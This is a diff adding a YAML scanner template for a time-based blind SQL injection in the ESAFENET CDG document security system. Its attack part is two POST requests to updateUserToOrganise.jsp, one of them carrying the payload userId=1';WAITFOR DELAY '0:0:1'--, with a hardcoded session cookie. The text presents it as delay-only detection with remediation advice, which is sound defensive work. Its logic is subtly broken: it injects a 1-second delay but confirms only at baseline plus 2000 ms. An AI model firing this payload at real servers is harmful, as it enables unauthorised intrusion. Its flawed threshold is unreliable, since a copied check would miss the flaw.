@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1189
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /CDGServer3/user/updateUserToOrganise.jsp;Service
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: JSESSIONID=719804E36DC9165F889264FEFC9C60C3; Path=/CDGServer3; HttpOnly
+    PostData: userId=1';0--
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /CDGServer3/user/updateUserToOrganise.jsp;Service
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: JSESSIONID=719804E36DC9165F889264FEFC9C60C3; Path=/CDGServer3; HttpOnly
+    PostData: userId=1';WAITFOR DELAY '0:0:1'--
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 2000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - esafenet
+Tags:
+  - sqli
+  - info-leak
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 亿赛通电子文档安全管理系统updateUserToOrganise存在后台SQL注入漏洞
+    Description: |-
+      亿赛通电子文档安全管理系统（简称：CDG）是一款电子文档安全加密软件，该系统利用驱动层透明加密技术，通过对电子文档的加密保护，防止内部员工泄密和外部人员非法窃取企业核心重要数据资产，对电子文档进行全生命周期防护，系统具有透明加密、主动加密、智能加密等多种加密方式，用户可根据部门涉密程度的不同（如核心部门和普通部门），部署力度轻重不一的梯度式文档加密防护，实现技术、管理、审计进行有机的结合，在内部构建起立体化的整体信息防泄露体系，使得成本、效率和安全三者达到平衡，实现电子文档的数据安全。亿赛通电子文档安全管理系统updateUserToOrganise存在后台SQL注入漏洞，攻击者可通过该漏洞获取数据库敏感信息。
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MSSQL WAITFOR 延时 1 秒；注入趟耗时 ≥ 基线 + 2000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: app.name="ESAFENET 亿赛通文档安全管理系统" + 登录页面
+  en:
+    Name: ESAFENET SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MSSQL WAITFOR delay of 1 s; >= baseline + 2000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: ESAFENET
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
